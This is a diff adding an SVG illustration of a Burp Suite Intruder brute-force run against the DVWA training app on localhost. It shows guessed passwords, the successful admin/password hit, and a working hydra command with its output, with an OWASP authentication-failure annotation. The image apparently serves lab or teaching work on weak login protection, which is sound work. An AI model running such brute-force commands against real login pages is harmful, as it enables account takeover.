@@ -1,0 +1,100 @@
+<svg viewBox="0 0 780 460" xmlns="http://www.w3.org/2000/svg" font-family="'Courier New', monospace">
+  <!-- Burp Suite window -->
+  <rect width="780" height="460" rx="10" fill="#1e1e2e"/>
+  <rect width="780" height="36" rx="10" fill="#FF6633" opacity="0.9"/>
+  <rect y="20" width="780" height="16" fill="#FF6633" opacity="0.9"/>
+  <circle cx="20" cy="18" r="6" fill="#f38ba8"/>
+  <circle cx="40" cy="18" r="6" fill="#f9e2af"/>
+  <circle cx="60" cy="18" r="6" fill="#a6e3a1"/>
+  <text x="390" y="23" text-anchor="middle" fill="white" font-size="12" font-family="sans-serif" font-weight="bold">Burp Suite — Intruder Attack Results</text>
+
+  <!-- Tab bar -->
+  <rect x="0" y="36" width="780" height="24" fill="#2a1f1a"/>
+  <rect x="0" y="36" width="120" height="24" fill="#3a2a1a"/>
+  <text x="10" y="52" fill="#FF6633" font-size="11" font-family="sans-serif">Intruder</text>
+  <text x="130" y="52" fill="#888" font-size="11" font-family="sans-serif">Repeater</text>
+  <text x="220" y="52" fill="#888" font-size="11" font-family="sans-serif">Target</text>
+
+  <!-- Results table header -->
+  <rect x="0" y="60" width="780" height="22" fill="#2a2a3e"/>
+  <text x="10" y="75" fill="#89b4fa" font-size="11" font-family="sans-serif">#</text>
+  <text x="40" y="75" fill="#89b4fa" font-size="11" font-family="sans-serif">Payload</text>
+  <text x="200" y="75" fill="#89b4fa" font-size="11" font-family="sans-serif">Status</text>
+  <text x="280" y="75" fill="#89b4fa" font-size="11" font-family="sans-serif">Length</text>
+  <text x="380" y="75" fill="#89b4fa" font-size="11" font-family="sans-serif">Response</text>
+
+  <!-- Results rows -->
+  <!-- Failed attempts -->
+  <rect x="0" y="82" width="780" height="16" fill="#1a1a2a"/>
+  <text x="10" y="94" fill="#6c7086" font-size="11">1</text>
+  <text x="40" y="94" fill="#6c7086" font-size="11">password123</text>
+  <text x="200" y="94" fill="#f38ba8" font-size="11">200</text>
+  <text x="280" y="94" fill="#6c7086" font-size="11">4891</text>
+  <text x="380" y="94" fill="#6c7086" font-size="11">Username and/or password incorrect.</text>
+
+  <rect x="0" y="98" width="780" height="16" fill="#252535"/>
+  <text x="10" y="110" fill="#6c7086" font-size="11">2</text>
+  <text x="40" y="110" fill="#6c7086" font-size="11">admin123</text>
+  <text x="200" y="110" fill="#f38ba8" font-size="11">200</text>
+  <text x="280" y="110" fill="#6c7086" font-size="11">4891</text>
+  <text x="380" y="110" fill="#6c7086" font-size="11">Username and/or password incorrect.</text>
+
+  <rect x="0" y="114" width="780" height="16" fill="#1a1a2a"/>
+  <text x="10" y="126" fill="#6c7086" font-size="11">3</text>
+  <text x="40" y="126" fill="#6c7086" font-size="11">letmein</text>
+  <text x="200" y="126" fill="#f38ba8" font-size="11">200</text>
+  <text x="280" y="126" fill="#6c7086" font-size="11">4891</text>
+  <text x="380" y="126" fill="#6c7086" font-size="11">Username and/or password incorrect.</text>
+
+  <rect x="0" y="130" width="780" height="16" fill="#252535"/>
+  <text x="10" y="142" fill="#6c7086" font-size="11">4</text>
+  <text x="40" y="142" fill="#6c7086" font-size="11">qwerty</text>
+  <text x="200" y="142" fill="#f38ba8" font-size="11">200</text>
+  <text x="280" y="142" fill="#6c7086" font-size="11">4891</text>
+  <text x="380" y="142" fill="#6c7086" font-size="11">Username and/or password incorrect.</text>
+
+  <!-- Successful hit — highlighted -->
+  <rect x="0" y="146" width="780" height="18" fill="#1a3a1a"/>
+  <rect x="0" y="146" width="4" height="18" fill="#a6e3a1"/>
+  <text x="10" y="159" fill="#a6e3a1" font-size="12" font-weight="bold">5</text>
+  <text x="40" y="159" fill="#a6e3a1" font-size="12" font-weight="bold">password</text>
+  <text x="200" y="159" fill="#a6e3a1" font-size="12" font-weight="bold">200</text>
+  <text x="280" y="159" fill="#a6e3a1" font-size="12" font-weight="bold">5044 ★</text>
+  <text x="380" y="159" fill="#a6e3a1" font-size="12" font-weight="bold">Welcome to the password protected area admin</text>
+
+  <!-- More failed rows -->
+  <rect x="0" y="164" width="780" height="16" fill="#252535"/>
+  <text x="10" y="176" fill="#6c7086" font-size="11">6</text>
+  <text x="40" y="176" fill="#6c7086" font-size="11">iloveyou</text>
+  <text x="200" y="176" fill="#f38ba8" font-size="11">200</text>
+  <text x="280" y="176" fill="#6c7086" font-size="11">4891</text>
+  <text x="380" y="176" fill="#6c7086" font-size="11">Username and/or password incorrect.</text>
+
+  <rect x="0" y="180" width="780" height="16" fill="#1a1a2a"/>
+  <text x="10" y="192" fill="#6c7086" font-size="11">7</text>
+  <text x="40" y="192" fill="#6c7086" font-size="11">dragon</text>
+  <text x="200" y="192" fill="#f38ba8" font-size="11">200</text>
+  <text x="280" y="192" fill="#6c7086" font-size="11">4891</text>
+  <text x="380" y="192" fill="#6c7086" font-size="11">Username and/or password incorrect.</text>
+
+  <!-- Stats panel -->
+  <rect x="0" y="215" width="780" height="1" fill="#45475a"/>
+  <rect x="0" y="216" width="780" height="80" fill="#161622"/>
+  <text x="16" y="236" fill="#89b4fa" font-size="12" font-family="sans-serif" font-weight="bold">Attack Statistics</text>
+  <text x="16" y="256" fill="#cdd6f4" font-size="11" font-family="sans-serif">Requests sent: 500   |   Successful logins: 1   |   Duration: 12.4s</text>
+  <text x="16" y="272" fill="#cdd6f4" font-size="11" font-family="sans-serif">Target: localhost/dvwa/vulnerabilities/brute/   |   Method: GET   |   No rate limiting detected</text>
+  <text x="16" y="288" fill="#f9e2af" font-size="11" font-family="sans-serif">Wordlist: rockyou.txt (500 entries tested)   |   Match filter: Response length &gt; 5000</text>
+
+  <!-- Hydra command reference -->
+  <rect x="0" y="310" width="780" height="60" fill="#0d1117"/>
+  <text x="16" y="330" fill="#3fb950" font-size="11">$ hydra -l admin -P /usr/share/wordlists/rockyou.txt localhost http-get-form</text>
+  <text x="16" y="346" fill="#3fb950" font-size="11">  "/dvwa/vulnerabilities/brute/:username=^USER^&amp;password=^PASS^&amp;Login=Login:incorrect"</text>
+  <text x="16" y="362" fill="#ff7b72" font-size="12" font-weight="bold">[80][http-get-form] host: localhost   login: admin   password: password</text>
+
+  <!-- Bottom annotation -->
+  <rect x="0" y="385" width="780" height="60" fill="#1f111a"/>
+  <rect x="0" y="385" width="4" height="60" fill="#f38ba8"/>
+  <text x="16" y="407" fill="#f38ba8" font-size="12" font-family="sans-serif" font-weight="bold">⚠ Brute Force Login Confirmed — No Rate Limiting or Account Lockout Detected</text>
+  <text x="16" y="423" fill="#ffa657" font-size="11" font-family="sans-serif">Credentials found: admin / password   |   No CAPTCHA, no lockout, no IP throttling</text>
+  <text x="16" y="439" fill="#8b949e" font-size="11" font-family="sans-serif">OWASP Risk: A07 — Identification and Authentication Failures</text>
+</svg>
